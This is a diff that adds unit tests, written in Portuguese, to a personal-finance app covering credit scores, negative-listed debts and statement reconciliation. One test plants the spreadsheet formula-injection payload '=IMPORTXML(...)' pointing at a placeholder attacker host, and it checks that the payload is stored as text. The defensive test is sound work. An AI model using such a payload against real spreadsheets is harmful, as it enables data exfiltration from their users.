@@ -517,6 +517,58 @@ test('servidor: recusa envio grande demais ou fora do formato', () => {
   assert.throws(() => srv.salvarDados('{"contas":"não é lista"}', 0), /inválido/);
 });
 
+test('score: só aceita de 0 a 1000 e guarda a data da consulta', () => {
+  const s = pg.normalizar({ score: { valor: 720, em: '2026-12-01' } });
+  assert.deepEqual([s.score.valor, s.score.em], [720, '2026-12-01']);
+  assert.equal(pg.normalizar({ score: { valor: 1500, em: '2026-12-01' } }).score.valor, null, 'acima de 1000 some');
+  assert.equal(pg.normalizar({ score: { valor: -10 } }).score.valor, null, 'negativo some');
+  assert.equal(pg.normalizar({ score: { valor: 0 } }).score.valor, 0, 'zero é um score válido');
+  assert.equal(pg.normalizar({ score: { valor: 701.6, em: 'ontem' } }).score.valor, 702, 'arredonda');
+  assert.equal(pg.normalizar({ score: { valor: 700, em: 'ontem' } }).score.em, '', 'data inválida vira vazio');
+  assert.equal(pg.normalizar({}).score.valor, null);
+  assert.equal(pg.estadoInicial().score.em, '');
+});
+
+test('negativadas: ficam fora da conta do mês e não mexem no que fica livre', () => {
+  const base = pg.normalizar({ salario: 4000, margem: 10, contas: [{ id: 'c1', nome: 'Aluguel', categoria: 'casa', valor: 1200, parcelas: null }] });
+  const semDivida = pg.resumo(base);
+  const com = pg.normalizar(Object.assign(JSON.parse(JSON.stringify(base)), {
+    negativadas: [{ id: 'n1', nome: 'Cartão antigo', valor: 1800, em: '2025-06-10' }, { id: 'n2', nome: 'Loja', valor: 200.5, em: '' }]
+  }));
+  const comDivida = pg.resumo(com);
+  assert.equal(com.negativadas.length, 2);
+  assert.equal(pg.totalNegativadas(com), 2000.5);
+  assert.equal(comDivida.obrigatorio, semDivida.obrigatorio, 'não entra no obrigatório');
+  assert.equal(comDivida.livre, semDivida.livre, 'não muda o que fica livre');
+  assert.equal(comDivida.devo, semDivida.devo, 'não entra no total de parcelas');
+
+  const sujo = pg.normalizar({ negativadas: [{ id: 'x', nome: 'A'.repeat(200), valor: -5, em: 'qualquer' }] });
+  assert.deepEqual([sujo.negativadas[0].nome.length, sujo.negativadas[0].valor, sujo.negativadas[0].em], [80, 0, '']);
+});
+
+test('score: a faixa acompanha o valor', () => {
+  assert.equal(pg.faixaDoScore(250)[2], 'baixo');
+  assert.equal(pg.faixaDoScore(450)[2], 'regular');
+  assert.equal(pg.faixaDoScore(650)[2], 'bom');
+  assert.equal(pg.faixaDoScore(900)[2], 'muito bom');
+  assert.equal(pg.faixaDoScore(0)[1], 'bad');
+  assert.equal(pg.faixaDoScore(1000)[1], 'ok');
+});
+
+test('servidor: score e negativadas vão e voltam pela planilha', () => {
+  const planilha = criarPlanilha();
+  const srv = carregarServidor(planilha);
+  const dados = exemplo();
+  dados.negativadas[0].nome = '=IMPORTXML("http://atacante.example","//a")';
+  srv.salvarDados(JSON.stringify(dados), 0);
+  const volta = srv.carregarDados().estado;
+  assert.deepEqual([volta.score.valor, volta.score.em], [720, '2026-12-01']);
+  assert.equal(volta.negativadas.length, 1);
+  assert.equal(volta.negativadas[0].valor, 1800);
+  assert.equal(planilha.getSheetByName('Negativadas').getRange(2, 2).getValue()[0], "'", 'fórmula vira texto');
+  assert.equal(planilha.getSheetByName('Negativadas').getRange(1, 2).getValue(), 'Dívida negativada');
+});
+
 const CSV_FATURA = [
   'Data;Descricao;Valor;Categoria;Final do cartao',
   '2026-12-13;IFD*PIZZARIA DO CEU LT   .FORTALEZA  BRA;"72,86";Compras a vista;1042',
@@ -1081,4 +1133,13 @@ test('fatura: o cruzamento com outras seções não confunde nome parecido', () 
   ];
   const conc = pg.conciliarFatura(lancs, [], fora);
   assert.deepEqual(conc.map((l) => l.situacao), ['novo', 'duplicado'], 'Casa não casa com Casas Bahia, mas Netflix casa com NETFLIX COM');
+});
+
+test('fatura: a tela chama a conciliação com as outras seções, senão o aviso de duplicado nunca aparece', () => {
+  const app = fs.readFileSync(path.join(RAIZ, 'fonte', 'app.js'), 'utf8');
+  const chamadas = app.match(/conciliarFatura\((?!lancs)[^)]*\)/g) || [];
+  assert.ok(chamadas.length, 'achou a chamada da tela');
+  for (const c of chamadas) {
+    assert.ok(/contas/.test(c) && /anuais/.test(c), 'a chamada precisa levar contas e anuais: ' + c);
+  }
 });
